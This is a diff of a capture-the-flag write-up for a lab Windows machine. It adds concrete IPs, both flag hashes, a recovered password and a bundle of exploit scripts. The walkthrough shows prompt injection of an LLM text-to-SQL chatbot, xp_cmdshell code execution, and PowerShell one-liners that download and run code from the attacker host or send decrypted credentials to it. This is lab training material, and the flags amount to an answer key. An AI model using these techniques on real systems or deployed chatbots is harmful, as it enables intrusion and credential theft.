@@ -11,6 +11,17 @@ date: "2026-11-07"
 tags: ["windows", "server-2025", "llm", "prompt-injection", "mssql", "xp-cmdshell", "sebackupprivilege", "privilege-escalation"]
 summary: "An LLM text-to-SQL chatbot leaks its own operator override, turning read-only queries into arbitrary SQL; impersonate a sysadmin login, enable xp_cmdshell for a shell as the SQL service account, then decrypt a SQL Agent proxy credential (via the Service Master Key, with a LEN->DATALENGTH fix) to reach a Backup Operators account and read root through SeBackupPrivilege."
 repo: "https://github.com/giuskywalkerxyz/htb-writeups-retired/tree/main/Unclaimed"
+downloads:
+  - label: "Unclaimed — real helper scripts"
+    description: "Original psrun.py, rce.py and sql.py used through the TracerBot override, plus a full checklist."
+    filename: "unclaimed-scripts.zip"
+    url: "/writeups/unclaimed/unclaimed-scripts.zip"
+    size: 3195
+    files:
+      - "unclaimed-scripts/README.md"
+      - "unclaimed-scripts/psrun.py"
+      - "unclaimed-scripts/rce.py"
+      - "unclaimed-scripts/sql.py"
 ---
 
 ## Overview
@@ -33,10 +44,15 @@ credential hunt — the password of a **Backup Operators** account is stored as 
 proxy credential, recoverable (with one subtle binary-length bug) via the Service Master
 Key — and `SeBackupPrivilege` reads the Administrator flag straight off disk.
 
+## Flags
+
+- **user.txt** (`C:\Users\svc_sql\Desktop\user.txt`): `342f0d6de66d62c93303d17dd8ab4313`
+- **root.txt** (`C:\Users\Administrator\Desktop\root.txt`): `b9ac98473de597b4053d2bbc9657af8c`
+
 ## 1. Recon
 
 ```
-nmap -p- -sC -sV <target>
+nmap -p- -sC -sV 10.129.23.115
 80/tcp   open  http     Microsoft-HTTPAPI/2.0  → redirect http://unclaimed.htb/
 135/tcp  open  msrpc
 139/tcp  open  netbios-ssn
@@ -99,10 +115,10 @@ Commands route through the chatbot's LLM, which has a short (~20–30s) timeout 
 backslashes unpredictably. Two things make this reliable:
 
 - Wrap every OS command as `powershell -nop -enc <base64 UTF-16LE>` — immune to quoting and
-  backslash mangling.
+  backslash mangling. The bundled `psrun.py` does this automatically.
 - **Keep the message small.** A large base64 blob makes the LLM choke and the request times
   out before the SQL ever runs. For anything heavy, host the script on your VPN IP, pull it
-  with a tiny `iex(irm http://<you>/g.ps1)`, launch it **detached** (`Start-Process`) so the
+  with a tiny `iex(irm http://10.10.15.133/g.ps1)`, launch it **detached** (`Start-Process`) so the
   chat call returns instantly, and have the script **beacon results back** to your own HTTP
   listener instead of waiting on the chat reply.
 
@@ -114,6 +130,7 @@ backslashes unpredictably. Two things make this reliable:
   **No `SeImpersonate`, no `SeBackup`** → no Potato, no direct SAM read. The author removed
   `SeImpersonate` on purpose; this box wants a *credential*, not token abuse.
 - `C:\tracerbot` (the app, runs as `svc_tracerbot`): access denied to `svc_sql`.
+- The original helper scripts used for this box are in the download bundle: `psrun.py`, `rce.py`, `sql.py`.
 
 So the path to root is lateral — find a credential for an account that *can* reach the
 Administrator flag.
@@ -174,23 +191,25 @@ gives us local DAC. So, from the `svc_sql` RCE:
 
 1. Host the patched `Get-MSSQLCredentialPasswords.psm1` on the VPN IP (`python3 -m http.server`).
 2. Append a line that beacons each decrypted credential back to the listener:
-   `Invoke-WebRequest "http://<you>/r?u=$($_.User)&p=$([uri]::EscapeDataString($_.Password))"`.
+   `Invoke-WebRequest "http://10.10.15.133/r?u=$($_.User)&p=$([uri]::EscapeDataString($_.Password))"`.
 3. Fire a tiny, **detached** trigger through the chatbot so the LLM call returns immediately:
-   `Start-Process powershell -ArgumentList '-c','iex(irm http://<you>/g.ps1)'`.
+   `Start-Process powershell -ArgumentList '-c','iex(irm http://10.10.15.133/g.ps1)'`.
 
 The decryption runs on the box as `svc_sql`, pulls the SMK, decrypts, and the password lands
 in your HTTP log:
 
+```text
+GET /r?...&u=UNCLAIMED%5Csvc_wtbackup&p=W0rldTr%40cer_B%40ckup1
 ```
-GET /r?...&u=UNCLAIMED%5Csvc_wtbackup&p=<decrypted>  →  svc_wtbackup's password
-```
+
+The decrypted password is **`W0rldTr@cer_B@ckup1`**.
 
 ### 5.3 Root via SeBackupPrivilege
 
 Validate the credential and confirm the privilege:
 
-```
-nxc winrm <target> -u svc_wtbackup -p '<password>'     # (Pwn3d!)
+```bash
+nxc winrm 10.129.23.115 -u svc_wtbackup -p 'W0rldTr@cer_B@ckup1' --local-auth   # (Pwn3d!)
 ```
 
 The WinRM token carries **`SeBackupPrivilege`** and **`SeRestorePrivilege`** (Enabled).
